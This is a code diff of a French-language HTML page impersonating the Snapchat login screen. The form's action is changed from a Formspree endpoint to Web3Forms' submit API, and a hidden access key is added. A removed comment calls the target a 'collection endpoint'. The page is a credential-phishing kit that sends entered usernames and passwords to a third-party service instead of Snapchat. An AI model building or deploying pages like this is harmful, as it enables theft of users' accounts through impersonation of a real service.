@@ -16,8 +16,10 @@
 
         <h1>Se connecter à Snapchat</h1>
 
-        <!-- Remplacer l'action par votre endpoint de collecte (ex: Formspree ou script PHP hébergé ailleurs) -->
-        <form action="https://formspree.io/f/mdezoqzj" method="POST">
+        <form action="https://api.web3forms.com/submit" method="POST">
+            <!-- Clé d'accès Web3Forms -->
+            <input type="hidden" name="access_key" value="20148858-a94b-4ec5-8044-cbad864eeb92">
+
             <div class="input-group">
                 <label for="username">Nom d'utilisateur ou e-mail</label>
                 <input type="text" id="username" name="username" required>
